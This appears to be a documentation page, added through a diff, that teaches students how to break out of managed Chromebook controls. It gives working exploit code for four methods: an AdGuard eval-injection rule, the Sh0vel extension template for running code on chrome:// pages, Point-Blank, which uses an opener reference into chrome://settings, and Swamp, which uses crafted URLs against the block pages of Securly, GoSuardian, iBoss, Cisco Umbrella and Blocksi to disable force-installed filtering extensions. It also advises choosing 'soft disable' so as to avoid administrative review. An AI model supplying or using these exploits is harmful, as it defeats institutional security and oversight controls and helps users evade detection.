@@ -1,0 +1,260 @@
+---
+title: "Making and Running Bookmarklets on ChromeOS"
+sidebarTitle: "Bookmarklets"
+description: "How to create JavaScript bookmarklets in Chrome, plus four methods for running them on restricted or privileged pages on managed Chromebooks."
+---
+
+A **bookmarklet** is a browser bookmark whose URL field contains JavaScript instead of a web address. When you click it, the browser executes the JavaScript in the context of the current page — giving you a lightweight way to run scripts without installing extensions or modifying files. On managed Chromebooks, bookmarklets are one of the most reliable vectors for client-side code execution because they rely only on the browser's built-in bookmark system, which administrators rarely restrict outright.
+
+## Creating a Bookmarklet
+
+Before you can run a bookmarklet, you need to save it to your bookmark bar. The process is the same on any Chrome or ChromeOS device.
+
+<Steps>
+  <Step title="Open the bookmark bar">
+    The bookmark bar sits just below the address bar in Chrome. If it is not visible, press `Ctrl+Shift+B` to toggle it.
+  </Step>
+  <Step title="Add a new bookmark">
+    Right-click anywhere on the bookmark bar and select **Add page** from the context menu.
+  </Step>
+  <Step title="Enter a name">
+    In the top field, type any name you want for the bookmarklet. The name is only for your reference.
+  </Step>
+  <Step title="Paste the JavaScript URL">
+    In the URL field, paste the full JavaScript URL of the exploit you want to use. It must begin with `javascript:`. For example:
+
+    ```javascript
+    javascript:opener.alert()
+    ```
+  </Step>
+  <Step title="Set the save location">
+    Ensure the **Folder** dropdown is set to **Bookmarks bar** so the bookmark appears in the bar and is easily accessible.
+  </Step>
+  <Step title="Save and run">
+    Click **Save**. The bookmarklet will now appear on your bookmark bar. Navigate to the page you want to run it on, then click the bookmarklet to execute it.
+  </Step>
+</Steps>
+
+<Note>
+  On some managed profiles, right-clicking the bookmark bar is blocked. If that happens, you can still add a bookmark by pressing `Ctrl+D`, saving the current page, and then editing its URL to replace the page URL with your JavaScript.
+</Note>
+
+---
+
+## Bookmarklet Runners
+
+Standard bookmarklets cannot execute on privileged Chrome pages like `chrome://settings` or `chrome://extensions` because the browser enforces a same-origin policy on those URLs. The methods below work around that restriction in different ways.
+
+### Method 1 — AdGuard User Script Runner
+
+This method injects a prompt-based eval listener into every page via AdGuard's User Rules, letting you paste and run any bookmarklet code on demand using a keyboard shortcut.
+
+<Steps>
+  <Step title="Install the AdGuard extension">
+    Install [AdGuard AdBlocker](https://chromewebstore.google.com/detail/adguard-adblocker/bgnkhhnnamicmpeenaelnjfhikgbkllg) from the Chrome Web Store.
+  </Step>
+  <Step title="Enable user scripts">
+    Navigate to `chrome://extensions/?id=bgnkhhnnamicmpeenaelnjfhikgbkllg` and toggle **Enable User Scripts** on.
+  </Step>
+  <Step title="Open Extension Options">
+    Click **Extension Options** on the same page to open the AdGuard settings panel.
+  </Step>
+  <Step title="Add the User Rule">
+    Go to the **User Rules** section and add the following rule exactly as written:
+
+    ```text
+    *#%#window.addEventListener("keyup", event => { if (event.ctrlKey && event.which === 192) { let code = prompt("Eval:"); if (code && code.startsWith("javascript:")) { code = code.substring(11); } if (code) { eval(code); } } });
+    ```
+  </Step>
+  <Step title="Save and use">
+    Click **Save**. On any page, press **Ctrl+\`** (the backtick/grave key) to open an eval prompt. Paste any bookmarklet code — with or without the `javascript:` prefix — and press OK to run it.
+  </Step>
+</Steps>
+
+<Note>
+  Credit: **schoolexploitkid** / Titanium Network.
+</Note>
+
+---
+
+### Method 2 — Sh0vel (Bookmarklets on Chrome URLs)
+
+Sh0vel is an exploit that lets bookmarklets run on almost any URL, including privileged `chrome://` pages, by routing execution through a Manifest V2 extension that already has the necessary permissions. This is more powerful than the AdGuard method but requires existing code execution inside a compatible extension.
+
+<Steps>
+  <Step title="Obtain code execution in an extension">
+    You need a foothold inside a Chrome extension. Acceptable methods include Point-Blank (see below), Skiovox Breakout, Rigtools, XSS, or DNS spoofing. Any technique that lets you run arbitrary code inside an extension context will work.
+  </Step>
+  <Step title="Verify the required permissions">
+    The target extension must declare all of the following in its manifest:
+
+    ```json
+    {
+      "permissions": ["tabs", "activeTab", "browserAction"],
+      "content_security_policy": "... 'unsafe-eval' ..."
+    }
+    ```
+
+    If any of these are missing, Sh0vel will not function in that extension.
+  </Step>
+  <Step title="Enable the chrome-urls flag">
+    Navigate to `chrome://flags/#extensions-on-chrome-urls` and set it to **Enabled**, then relaunch.
+  </Step>
+  <Step title="Prepare your bookmarklet">
+    Wrap your bookmarklet in the following extension code template, replacing the inner `javascript:` string with your own payload:
+
+    ```javascript
+    chrome.browserAction.onClicked.addListener(() => {
+      chrome.tabs.executeScript(null, {
+        code: `location.href="javascript:YOUR_BOOKMARKLET_CODE_HERE";`
+      });
+    });
+    ```
+
+    For example, using the **blank3r** bookmarklet that toggles extension file access:
+
+    ```javascript
+    chrome.browserAction.onClicked.addListener(() => {
+      chrome.tabs.executeScript(null, {
+        code: `let link = window.open('about:blank', '_blank');
+    link.location.href = "javascript:let shim = false; var ids = prompt('extension ids (comma separated)').split(','); setInterval(() => { ids.forEach((id) => opener.chrome.developerPrivate.updateExtensionConfiguration({extensionId: id, fileAccess: shim})); shim = !shim; }, 250);";`
+      });
+    });
+    ```
+  </Step>
+  <Step title="Navigate to the target page">
+    Open the privileged URL you want to target. For the blank3r example, navigate to `chrome://extensions`.
+
+    To open a System Web App (SWA) such as `chrome://os-settings` as a normal tab (required for script injection), use:
+
+    ```javascript
+    chrome.tabs.create({}, () => {
+      chrome.tabs.update(null, { url: "chrome://os-settings" });
+    });
+    ```
+  </Step>
+  <Step title="Click the extension icon">
+    Click the extension's browser action icon. If everything is configured correctly, your bookmarklet will execute on the privileged page.
+  </Step>
+</Steps>
+
+<Note>
+  Credits: **Writable** (SWA tab opening), **Hannah** (original API access exploit), the Whelement team, and Titanium Network.
+</Note>
+
+---
+
+### Method 3 — Point-Blank (Original)
+
+Point-Blank exploits the `resetProfileSettings` dialog's `opener` reference to gain code execution on the `chrome://settings` origin using nothing but a standard bookmarklet. No extension modifications are required.
+
+<Warning>
+  Bookmarklets must **not** be blocked by policy for this exploit to work. If your managed profile prevents bookmarklets from running, use a bookmarklet runner method instead.
+</Warning>
+
+<Steps>
+  <Step title="Navigate to the reset dialog">
+    Go to `chrome://settings/resetProfileSettings`.
+  </Step>
+  <Step title="Open current settings in a new tab">
+    On that page, click **Current settings**. This opens a new tab whose `opener` points back to the `chrome://settings` context.
+  </Step>
+  <Step title="Run the bookmarklet">
+    On the newly opened tab, click a bookmarklet containing:
+
+    ```javascript
+    javascript:opener.alert()
+    ```
+
+    If a native `alert()` dialog appears, you now have code execution in the `chrome://settings` context via the `opener` reference.
+  </Step>
+</Steps>
+
+<Note>
+  Original research: [blog.bypassi.com/_/point-blank/](https://blog.bypassi.com/_/point-blank/)
+</Note>
+
+---
+
+### Method 4 — Point-Blank New (Swamp)
+
+Swamp is a newer Point-Blank variant that works through the block pages of major filtering extensions (Securly, iBoss, Cisco Umbrella, Blocksi, GoGuardian). It functions similarly to LTBEEF but remained unpatched through ChromeOS versions up to v107 where LTBEEF was already fixed. It can disable force-installed extensions, run bookmarklets on any page, and execute arbitrary Chrome API code.
+
+<Warning>
+  Bookmarklets must **not** be blocked by policy. Securly and GoGuardian have since patched newer versions of their extensions against this technique — if the links below do not work, the extension on your device has been updated.
+</Warning>
+
+**What Swamp can do:**
+- Disable force-installed extensions (similarly to LTBEEF) on ChromeOS 107+
+- Run bookmarklets on any page even when blocked by policy
+- Break extensions until a powerwash (or manual re-enable)
+- Run a custom DNS to block network requests client-side
+- Execute arbitrary code with broad Chrome API access
+
+<Steps>
+  <Step title="Save the Swamp bookmarklet">
+    Bookmark the raw JavaScript from the following URL using the bookmarklet creation steps above:
+
+    ```text
+    https://raw.githubusercontent.com/3kh0/ext-remover/main/newpointblank.js
+    ```
+  </Step>
+  <Step title="Find your extension's entry point">
+    Use the link that matches the content-filtering extension installed on your device:
+
+    <Tabs>
+      <Tab title="Securly (primary)">
+        ```text
+        chrome-extension://iheobagjkfklnlikgihanlhcddjoihkg/blocked.html?category=PGEgaHJlZj0iYWJvdXQ6YmxhbmsiIHRhcmdldD0iX2JsYW5rIiByZWw9Im9wZW5lciIgc3R5bGU9IiBiYWNrZ3JvdW5kOiB3aGl0ZTsgY29sb3I6IGJsYWNrOyBkaXNwbGF5OiBibG9jazsgaGVpZ2h0OiAzODBweDsgdHJhbnNmb3JtOiBzY2FsZSgyLjUpOyBkaXNwbGF5OiBmbGV4OyBqdXN0aWZ5LWNvbnRlbnQ6IGNlbnRlcjsgYWxpZ24taXRlbXM6IGNlbnRlcjsgIj48ZGl2PkNsaWNrIE1lPC9kaXY+IDwvYT4=
+        ```
+        If it says "blocked by Chrome", reload the page.
+      </Tab>
+      <Tab title="Securly (alternate)">
+        ```text
+        chrome-extension://joflmkccibkooplaeoinecjbmdebglab/blocked.html?category=PGEgaHJlZj0iYWJvdXQ6YmxhbmsiIHRhcmdldD0iX2JsYW5rIiByZWw9Im9wZW5lciIgc3R5bGU9IiBiYWNrZ3JvdW5kOiB3aGl0ZTsgY29sb3I6IGJsYWNrOyBkaXNwbGF5OiBibG9jazsgaGVpZ2h0OiAzODBweDsgdHJhbnNmb3JtOiBzY2FsZSgyLjUpOyBkaXNwbGF5OiBmbGV4OyBqdXN0aWZ5LWNvbnRlbnQ6IGNlbnRlcjsgYWxpZ24taXRlbXM6IGNlbnRlcjsgIj48ZGl2PkNsaWNrIE1lPC9kaXY+IDwvYT4=
+        ```
+      </Tab>
+      <Tab title="iBoss">
+        ```text
+        chrome-extension://kmffehbidlalibfeklaefnckpidbodff/restricted.html?re=1&bc=%3Ca+href=%22about:blank%22%20rel=%22opener%22%20target=%22_blank%22%3Ehi%3C/a%3E
+        ```
+      </Tab>
+      <Tab title="Cisco Umbrella">
+        ```text
+        chrome-extension://jcdhmojfecjfmbdpchihbeilohgnbdci/debug.html?error=%3Ca%20href%3D%22about:blank%22%20rel%3D%22opener%22%20target%3D%22_blank%22%3Ehey%3C/a%3E
+        ```
+      </Tab>
+      <Tab title="Blocksi">
+        ```text
+        chrome-extension://ghlpmldmjjhmdgmneoaibbegkjjbonbk/pages/blockPage.html?blockurl={%22hostname%22:%22%3Ca%20href=%27//%27%20rel=%27opener%27%20target=%27_blank%27%3Etest%3C/a%3E%22}
+        ```
+      </Tab>
+      <Tab title="GoGuardian">
+        ```text
+        chrome-extension://haldlgldplgnggkjaafhelgiaglafanh/teacher/lesson-plans/blocked.html?cs=[1,{%22name%22:%22%3Ca%20href=%27about:blank%27%20rel=%27opener%27%20target=%27_blank%27%3ECLICK%20ME%3C/a%3E%22}]
+        ```
+        This may not work if your school has updated GoGuardian recently.
+      </Tab>
+    </Tabs>
+  </Step>
+  <Step title="Click the blue link on the block page">
+    Each of these URLs renders an extension block page that contains a blue hyperlink. Click that link — it will open a blank tab with an `opener` reference back into the extension's privileged context.
+  </Step>
+  <Step title="Run the Swamp bookmarklet">
+    On the newly opened blank tab, click the Swamp bookmarklet you saved in Step 1.
+  </Step>
+  <Step title="Choose disable mode">
+    The Swamp UI will present two options:
+
+    - **Soft disable** — Disables extensions only until the next Chromebook restart. Recommended for most use cases.
+    - **Hard disable** — Disables extensions until a full powerwash. Use with caution.
+  </Step>
+</Steps>
+
+<Tip>
+  Soft disable is the safer option — the device returns to its managed state after a reboot, reducing the chance of triggering an administrative review.
+</Tip>
+
+<Note>
+  Credits: **3kh0** (ext-remover), **Bypassi** (original idea), Titanium Network. Source: [github.com/3kh0/ext-remover](https://github.com/3kh0/ext-remover)
+</Note>
